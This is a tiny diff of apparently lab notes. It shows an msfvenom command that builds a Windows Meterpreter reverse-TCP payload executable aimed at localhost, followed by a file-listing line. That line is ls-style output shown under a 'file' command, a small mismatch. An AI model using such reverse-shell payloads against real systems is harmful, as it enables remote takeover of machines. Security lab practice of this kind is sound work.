@@ -1,3 +1,4 @@
 $ msfvenom -p windows/meterpreter/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f exe -o payload.exe
 
 $ file payload.exe
+-rw-r--r-- 1 SHAHANA SHAHANA 7.0K Jan  2 22:19 payload.exe
